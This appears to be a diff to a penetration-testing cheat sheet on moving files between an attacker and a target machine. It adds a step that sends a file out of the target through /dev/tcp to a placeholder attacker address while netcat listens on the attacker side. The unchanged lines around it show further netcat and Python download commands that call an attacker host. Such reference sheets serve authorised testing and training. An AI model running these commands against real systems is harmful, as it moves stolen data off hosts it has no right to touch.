@@ -40,6 +40,12 @@ scp user@TARGET:/tmp/file ./
 # Attacker: nc -lnvp 9999 < file_to_send
 nc ATTACKER 9999 > /tmp/received_file
 
+# Target to Attacker 
+# Target 
+cat name.file > /dev/tcp/ATTACKER-IP/PORT
+# Attacker
+nc -lvnp PORT > name.file 
+
 # Python one-liner download
 python3 -c 'import urllib.request; urllib.request.urlretrieve("http://ATTACKER:8000/file", "/tmp/file")'
 
